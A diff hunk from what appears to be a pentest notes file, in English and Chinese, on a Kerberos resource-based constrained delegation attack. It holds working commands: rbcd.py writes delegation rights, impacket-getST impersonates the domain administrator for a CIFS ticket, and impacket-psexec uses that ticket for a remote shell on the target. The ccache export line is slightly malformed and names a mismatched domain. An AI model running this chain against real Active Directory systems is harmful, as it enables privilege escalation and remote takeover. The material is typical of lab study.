@@ -170,6 +170,8 @@ python3 rbcd.py -action write -delegate-to "target$" -delegate-from "evilpc$" -d
 -delegate-from machine account we control
 -delegate-to 目标机器账号(要攻击的机器)
 ```
+Use S4U impersonate admin, take TGT
+```
 impacket-getST -spn cifs/target.corp.com -impersonate administrator 'corp.com/evilpc$:h4x' -dc-ip dc_ip
 export KRB5CCNAME = path_to_Administrator@cifs_resourcedc.resourced.local@RESOURCED.LOCAL.ccache
 impacket-psexec administrator@target.corp.com -k -no-pass
